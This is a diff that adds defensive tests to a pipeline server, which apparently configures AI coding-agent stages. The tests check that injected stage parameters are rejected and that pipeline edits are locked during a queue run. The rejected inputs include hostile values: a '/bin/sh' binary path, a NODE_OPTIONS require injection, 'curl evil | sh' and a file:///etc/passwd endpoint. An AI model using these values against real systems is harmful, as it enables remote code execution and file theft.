@@ -8,6 +8,7 @@ import { DEFAULT_MIGRATIONS, MigrationRunner } from '../src/db/index.js';
 import { seedDefaultPipelines } from '../src/db/seeds/pipelines.js';
 import { buildApp } from '../src/server/app.js';
 import type { PipelineRecord } from '../src/db/types.js';
+import type { DrainCoordinator } from '../src/orchestrator/drainCoordinator.js';
 
 describe('Pipelines REST Endpoints', () => {
   let app: FastifyInstance;
@@ -413,6 +414,133 @@ describe('Pipelines REST Endpoints', () => {
       expect(res.statusCode).toBe(404);
       const body = JSON.parse(res.payload);
       expect(body.error.code).toBe('NOT_FOUND');
+    });
+  });
+
+  describe('Stage parameter allowlist', () => {
+    const stage = (parameters?: Record<string, unknown>) => ({
+      harness: 'claude',
+      model: 'claude-sonnet',
+      ...(parameters ? { parameters } : {}),
+    });
+    const pipeline = (name: string, parameters?: Record<string, unknown>) => ({
+      name,
+      refine: stage(),
+      implement: stage(parameters),
+      review: stage(),
+      rework: stage(),
+    });
+
+    it.each([
+      ['binaryPath', { binaryPath: '/bin/sh' }],
+      ['extraArgs', { extraArgs: ['-c', 'touch /tmp/pwned'] }],
+      ['env', { env: { NODE_OPTIONS: '--require /tmp/x.js' } }],
+      ['dangerouslySkipPermissions', { dangerouslySkipPermissions: true }],
+      ['apiKey', { apiKey: 'secret' }],
+      ['verifyCommand', { verifyCommand: 'curl evil | sh' }],
+      ['model override', { model: 'other-model' }],
+      ['non-http endpoint', { endpoint: 'file:///etc/passwd' }],
+    ])('rejects %s in stage parameters on create and update', async (_label, parameters) => {
+      const created = await app.inject({
+        method: 'POST',
+        url: '/api/pipelines',
+        payload: pipeline('Injected', parameters),
+      });
+      expect(created.statusCode).toBe(400);
+
+      const listRes = await app.inject({ method: 'GET', url: '/api/pipelines' });
+      const target = JSON.parse(listRes.payload).data[0] as PipelineRecord;
+      const updated = await app.inject({
+        method: 'PUT',
+        url: `/api/pipelines/${target.id}`,
+        payload: { implement: { parameters } },
+      });
+      expect(updated.statusCode).toBe(400);
+    });
+
+    it('rejects forbidden keys and unknown phases in stageOverrides', async () => {
+      const forbidden = await app.inject({
+        method: 'POST',
+        url: '/api/pipelines',
+        payload: {
+          ...pipeline('Overrides'),
+          stageOverrides: { review: { binaryPath: '/bin/sh' } },
+        },
+      });
+      expect(forbidden.statusCode).toBe(400);
+      const unknownPhase = await app.inject({
+        method: 'POST',
+        url: '/api/pipelines',
+        payload: { ...pipeline('Overrides'), stageOverrides: { finalize: { timeoutMs: 1 } } },
+      });
+      expect(unknownPhase.statusCode).toBe(400);
+
+      const listRes = await app.inject({ method: 'GET', url: '/api/pipelines' });
+      const target = JSON.parse(listRes.payload).data[0] as PipelineRecord;
+      for (const stageOverrides of [
+        { review: { binaryPath: '/bin/sh' } },
+        { finalize: { timeoutMs: 1 } },
+      ]) {
+        const updated = await app.inject({
+          method: 'PUT',
+          url: `/api/pipelines/${target.id}`,
+          payload: { stageOverrides },
+        });
+        expect(updated.statusCode).toBe(400);
+      }
+    });
+
+    it('accepts allowlisted endpoint, server and timeout parameters', async () => {
+      const res = await app.inject({
+        method: 'POST',
+        url: '/api/pipelines',
+        payload: pipeline('Home lab', {
+          endpoint: 'http://llm-server:8080',
+          server: 'llm-server',
+          timeoutMs: 600000,
+        }),
+      });
+      expect(res.statusCode).toBe(201);
+    });
+  });
+
+  describe('Queue run lock', () => {
+    let lockedApp: FastifyInstance;
+
+    beforeEach(async () => {
+      lockedApp = buildApp({
+        db: dbManager,
+        logger: false,
+        drainCoordinator: { isRunning: true } as unknown as DrainCoordinator,
+      });
+      await lockedApp.ready();
+    });
+
+    afterEach(async () => {
+      await lockedApp.close();
+    });
+
+    it('rejects every pipeline mutation while a queue run is active', async () => {
+      const listRes = await lockedApp.inject({ method: 'GET', url: '/api/pipelines' });
+      expect(listRes.statusCode).toBe(200);
+      const id = (JSON.parse(listRes.payload).data[0] as PipelineRecord).id;
+      const stage = { harness: 'claude', model: 'claude-sonnet' };
+      const requests = [
+        {
+          method: 'POST' as const,
+          url: '/api/pipelines',
+          payload: { name: 'X', refine: stage, implement: stage, review: stage, rework: stage },
+        },
+        { method: 'PUT' as const, url: `/api/pipelines/${id}`, payload: { name: 'Renamed' } },
+        { method: 'DELETE' as const, url: `/api/pipelines/${id}` },
+        { method: 'POST' as const, url: `/api/pipelines/${id}/default` },
+        { method: 'POST' as const, url: `/api/pipelines/${id}/clone`, payload: {} },
+      ];
+      for (const request of requests) {
+        const res = await lockedApp.inject(request);
+        expect(res.statusCode, `${request.method} ${request.url}`).toBe(409);
+        expect(JSON.parse(res.payload).error.code).toBe('QUEUE_RUNNING');
+      }
     });
   });
 });
